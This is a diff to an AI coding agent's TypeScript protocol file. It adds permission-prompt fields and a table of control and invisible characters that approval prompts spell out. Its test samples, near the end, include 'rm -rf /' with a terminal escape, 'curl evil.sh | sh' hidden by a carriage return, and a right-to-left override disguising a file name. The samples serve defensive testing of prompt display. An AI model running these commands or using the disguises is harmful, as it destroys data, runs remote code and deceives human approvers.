@@ -269,6 +269,7 @@ export interface PendingAsk {
   options: ("once" | "always" | "reject")[]
   /** AskUser's own choices, in order, the first recommended; answer one with `permission.respond` reply `once` and the choice as the note. Absent for every other ask. */
   choices?: string[]
+  /** What an `always` covers: `tool`, and `pattern`, the scope to show with it - a rule pattern, or words for this exact call or for every call of the tool. `saves` is there when `remember: "user"` can save it as a rule; without it, saving would only be refused. `edit` is there when a narrower scope can be granted instead: the text an editor starts from, to be sent back edited as `permission.respond` `pattern`. A server that leaves it out does not read that field and would grant the whole offer. */
   alwaysScope?: Record<string, string>
   /** On a question relayed from a background run only: the asking it is. A daemon re-asks a re-issued call under the same `askId` with a fresh token, so `permission.respond` must echo this one; an answer naming another is refused `ask_reissued`. */
   askToken?: string
@@ -287,6 +288,14 @@ export interface PendingAsk {
     agentName?: string
     parentCallId?: string
   }
+  /** Why `always` is not among the options, in words to show; absent when it is, and for the model's own questions. */
+  alwaysAsks?: string
+  /** When the question was put, in epoch seconds of the server's clock. */
+  askedAt?: number
+  /** From when an answer is refused `ask_expired` and the call is rejected, in epoch seconds of the server's clock; absent on a relayed question that waits without limit. */
+  expiresAt?: number
+  /** Set for a client without the `approve` scope, which is told that a question is open and of which tool: its arguments, reason, diff, choices and options are left out. */
+  withheld?: true
 }
 
 export type PermissionMode = "default" | "accept-edits" | "plan" | "auto" | "dont-ask" | "bypass-permissions"
@@ -421,7 +430,7 @@ export interface TrustPrompt {
   kind: "trust"
   /** Which grant door this prompt is about — the project `.mcp.json` census verdict (`mcp`), a drifted MCP command needing re-approval (`mcp-pin`, which answers through the same list), lifecycle hooks, `` !`cmd` `` command shell forms, or the project settings layer. A grant lands the root in that door's `trustedProject*` list (see the census in `Bootstrap::pendingProjectTrust`). */
   target: "mcp" | "mcp-pin" | "hooks" | "commands" | "settings"
-  /** The project root the prompt is about — the exact string the grant writes into that door's trusted list. */
+  /** The project root the prompt is about — the exact string the grant writes into that door's trusted list; `.` for a viewer token. */
   root: string
   /** Why the prompt was put, for the panel line. */
   reason?: string
@@ -952,7 +961,7 @@ export interface Methods {
       showHidden?: boolean
     }
     result: {
-      /** The workspace root the listing is jailed to; left out for a viewer when it is not the server's own. */
+      /** The workspace root the listing is jailed to; left out for a viewer token. */
       root?: string
       /** Workspace-relative file paths, ranked; insert one after `@`. */
       matches: string[]
@@ -1206,6 +1215,8 @@ export interface Methods {
       remember?: "session" | "project" | "user"
       /** on an always to a protect-files policy question: file answers for that file alone, dir for everything under the matched protected directory; both are session grants, never saved; ignored by every other question */
       scope?: "file" | "dir"
+      /** on an always to a question whose `alwaysScope` has `edit`: the scope to remember in place of the offered one, written as `edit` is (`git push origin main`). It must cover this very call and allow nothing the offer does not; otherwise the answer is refused `scope_refused` with the reason, nothing is granted and the question stays open. `remember: "user"` then saves this scope */
+      pattern?: string
       /** on a reject: true when a person refused. The model is then told that the user rejected the call, and the note is passed on as the user's words; without it the note is passed on as a plain reason; the same holds for a question relayed from a background run */
       byUser?: boolean
       /** required on an answer to a question relayed from a background run: the `askToken` its `permission.asked` carried (missing: `ask_token_required`; an earlier asking's: `ask_reissued`); ignored by every other question */
@@ -1218,8 +1229,10 @@ export interface Methods {
       askId: string
       reply?: "once" | "always" | "reject" | null
       cascaded: string[]
-      /** With remember "user" on a hosted question: the notice naming where the answer's patterns were saved (or why they were not); null when the question had nothing generalisable to persist. */
+      /** With remember "user" on a hosted question: the notice naming where the answer's rule was saved, or why it was not; null when nobody asked to save. */
       saved?: string | null
+      /** What the session allows from now on because of this answer, in the words of the question's `alwaysScope`, or the paths of a protect-files question; null when nothing is remembered. */
+      granted?: string | null
     }
   }
   /** The effective permission mode and rules, read-only; saved user-tier rows carry their tier and 1-based saved index. */
@@ -1361,7 +1374,7 @@ export interface Methods {
     result: {
       version: string
       protocol: number
-      /** The project served; left out for a viewer when it is not the server's own. */
+      /** The project served; left out for a viewer token. */
       root?: string | null
       providers?: string[]
       agents?: {
@@ -1498,6 +1511,8 @@ export interface Methods {
       limit?: number
       /** The revision a previous page reported; a page 2+ whose session re-rendered is refused export_changed so pages from two renders can never splice. */
       revision?: string
+      /** Leave out the arguments of calls that have not run and the words of refusals, as for a client without the approve scope. A gateway sends it for such a client, being the owner itself to the host it asks. */
+      withheld?: boolean
     }
     result: {
       format: "markdown" | "json" | "text"
@@ -1943,6 +1958,8 @@ export interface Methods {
       total: number
       isError: boolean
       more: boolean
+      /** Why the call never ran, when it was refused: Refused, Unanswered or Hook. */
+      denial?: string
     }
   }
   /** Announce client-hosted tools for this connection; an empty list withdraws them. */
@@ -2108,6 +2125,8 @@ export interface Methods {
   "workflow.runs": {
     params: {
       sessionId: SessionId
+      /** Leave out the arguments of calls that have not run and the words of refusals, as for a client without the approve scope. A gateway sends it for such a client, being the owner itself to the host it asks. */
+      withheld?: boolean
     }
     result: {
       items: ({
@@ -2468,6 +2487,7 @@ export interface Events {
     options: ("once" | "always" | "reject")[]
     /** AskUser's own choices, in order, the first recommended; answer one with `permission.respond` reply `once` and the choice as the note. Absent for every other ask. */
     choices?: string[]
+    /** What an `always` covers: `tool`, and `pattern`, the scope to show with it - a rule pattern, or words for this exact call or for every call of the tool. `saves` is there when `remember: "user"` can save it as a rule; without it, saving would only be refused. `edit` is there when a narrower scope can be granted instead: the text an editor starts from, to be sent back edited as `permission.respond` `pattern`. A server that leaves it out does not read that field and would grant the whole offer. */
     alwaysScope?: Record<string, string>
     /** On a question relayed from a background run only: the asking it is. A daemon re-asks a re-issued call under the same `askId` with a fresh token, so `permission.respond` must echo this one; an answer naming another is refused `ask_reissued`. */
     askToken?: string
@@ -2486,6 +2506,14 @@ export interface Events {
       agentName?: string
       parentCallId?: string
     }
+    /** Why `always` is not among the options, in words to show; absent when it is, and for the model's own questions. */
+    alwaysAsks?: string
+    /** When the question was put, in epoch seconds of the server's clock. */
+    askedAt?: number
+    /** From when an answer is refused `ask_expired` and the call is rejected, in epoch seconds of the server's clock; absent on a relayed question that waits without limit. */
+    expiresAt?: number
+    /** Set for a client without the `approve` scope, which is told that a question is open and of which tool: its arguments, reason, diff, choices and options are left out. */
+    withheld?: true
     sessionId: SessionId
   } | {
     askId: string
@@ -2493,7 +2521,7 @@ export interface Events {
     kind: "trust"
     /** Which grant door this prompt is about — the project `.mcp.json` census verdict (`mcp`), a drifted MCP command needing re-approval (`mcp-pin`, which answers through the same list), lifecycle hooks, `` !`cmd` `` command shell forms, or the project settings layer. A grant lands the root in that door's `trustedProject*` list (see the census in `Bootstrap::pendingProjectTrust`). */
     target: "mcp" | "mcp-pin" | "hooks" | "commands" | "settings"
-    /** The project root the prompt is about — the exact string the grant writes into that door's trusted list. */
+    /** The project root the prompt is about — the exact string the grant writes into that door's trusted list; `.` for a viewer token. */
     root: string
     /** Why the prompt was put, for the panel line. */
     reason?: string
@@ -2509,17 +2537,24 @@ export interface Events {
   "permission.resolved": {
     askId: string
     reply?: "once" | "always" | "reject"
+    /** The words given with the answer; only for a client with the approve scope. */
     note?: string
     cancelled?: boolean
     scope?: "file" | "dir"
+    /** The narrower scope an `always` was given for, in place of the offered one; only for a client with the approve scope. */
+    pattern?: string
     /** true on a reject a person made; absent on one the program made (a timeout, no approver) and on one whose client did not say. */
     byUser?: boolean
   }
   /** A question was answered or cancelled (permission.resolved for every client) — a background session's relayed question included, cancelled when its session settled unanswered. */
   "permission.settled": {
     sessionId: SessionId
+    /** The background session the question was relayed from. */
+    bgId?: string
     askId: string
     reply?: "once" | "always" | "reject"
+    /** The words given with the answer; only for a client with the approve scope. */
+    note?: string
     cancelled?: boolean
   }
   /** A one-line follow-up suggestion for the turn that just settled, proposed by the title model and billed on it; live-only, never a transcript row, and the next settle replaces it. */
@@ -2702,6 +2737,8 @@ export interface Events {
     name: string
     isError: boolean
     durationMs?: number
+    /** What the call ran with, when it is at most 8 KiB encoded; for a client that was not told when it started. */
+    arguments?: Record<string, unknown>
     /** At most 256 KiB; tool.output reads the rest. */
     content: string
     truncated?: boolean
@@ -2735,6 +2772,8 @@ export interface Events {
     toolCallId: string
     name: string
     arguments?: Record<string, unknown>
+    /** True for a client without the approve scope, whose arguments are left out until the call has run. */
+    withheld?: boolean
   }
   /** A command (/clear, /rewind, /undo, /redo, /compact) replaced transcript rows; what a client holds is out of date, and it subscribes again without afterSeq for a snapshot. */
   "transcript.rewritten": {
@@ -2849,3 +2888,31 @@ export const EVENT_KINDS: { readonly [E in EventName]: { readonly durable: boole
   "usage.updated": { durable: true, scope: "session" },
   "workflow.progress": { durable: false, scope: "session" },
 }
+
+/** The code points a permission prompt spells out, as [first, last] pairs: below U+0020 as `^X`, U+007F as `^?`, any other as `<U+XXXX>`. TAB and LF are layout and not listed. A variation selector (U+FE0E, U+FE0F) stands when a character of the class `emoji` is before it, or when it is part of a keycap. */
+export const SPELLED: { readonly ranges: readonly (readonly [number, number])[]; readonly emoji: string } = {"ranges":[[0,8],[11,31],[127,159],[173,173],[847,847],[1564,1564],[4447,4448],[6068,6069],[6155,6159],[8203,8207],[8232,8238],[8288,8303],[12644,12644],[57344,57345],[65024,65039],[65279,65279],[65440,65440],[65520,65531],[113824,113827],[119155,119162],[917504,921599],[983040,1114111]],"emoji":"[\\p{So}\\u{203C}\\u{2049}\\u{2139}\\u{2194}-\\u{21AA}\\u{25FD}\\u{25FE}\\u{3030}\\u{303D}\\u{1F3FB}-\\u{1F3FF}]"}
+
+/** Texts as code points, and how the server spells them: what `lib/visibleText.ts` is tested with. */
+export const SPELLED_SAMPLES: readonly { readonly codes: readonly number[]; readonly shown: string }[] = [
+  {"codes":[108,115,32,45,108,97],"shown":"ls -la"},
+  {"codes":[114,109,32,45,114,102,32,47,27,91,56,109,104,105,100,100,101,110],"shown":"rm -rf /^[[8mhidden"},
+  {"codes":[99,117,114,108,32,101,118,105,108,46,115,104,32,124,32,115,104,32,35,13,101,99,104,111,32,104,101,108,108,111],"shown":"curl evil.sh | sh #^Mecho hello"},
+  {"codes":[97,127,98,133,99],"shown":"a^?b<U+0085>c"},
+  {"codes":[111,110,101,10,116,119,111],"shown":"one\ntwo"},
+  {"codes":[114,109,32,8238,116,120,116,46,101,120,101,8236],"shown":"rm <U+202E>txt.exe<U+202C>"},
+  {"codes":[114,8203,109,8288,32,173,120],"shown":"r<U+200B>m<U+2060> <U+00AD>x"},
+  {"codes":[122,101,114,111,8205,106,111,105,110,8204,101,114],"shown":"zero<U+200D>join<U+200C>er"},
+  {"codes":[116,97,103,32,917569,917760],"shown":"tag <U+E0041><U+E0100>"},
+  {"codes":[112,114,105,118,97,116,101,32,983040,1114111,57344],"shown":"private <U+F0000><U+10FFFF><U+E000>"},
+  {"codes":[108,105,110,101,8232,112,97,114,97,8233],"shown":"line<U+2028>para<U+2029>"},
+  {"codes":[102,105,108,108,101,114,12644,4447,65440],"shown":"filler<U+3164><U+115F><U+FFA0>"},
+  {"codes":[10084,65039,32,104,101,97,114,116],"shown":"❤️ heart"},
+  {"codes":[169,65038,32,115,105,103,110],"shown":"©︎ sign"},
+  {"codes":[8252,65039,32,109,97,114,107],"shown":"‼️ mark"},
+  {"codes":[49,65039,8419,32,107,101,121,99,97,112],"shown":"1️⃣ keycap"},
+  {"codes":[49,65039,32,110,111,32,107,101,121,99,97,112],"shown":"1<U+FE0F> no keycap"},
+  {"codes":[120,65039,121],"shown":"x<U+FE0F>y"},
+  {"codes":[65039],"shown":"<U+FE0F>"},
+  {"codes":[128077,127995,65039,32,115,107,105,110],"shown":"👍🏻️ skin"},
+  {"codes":[97,99,99,101,110,116,115,32,233,32,20013,25991],"shown":"accents é 中文"},
+]
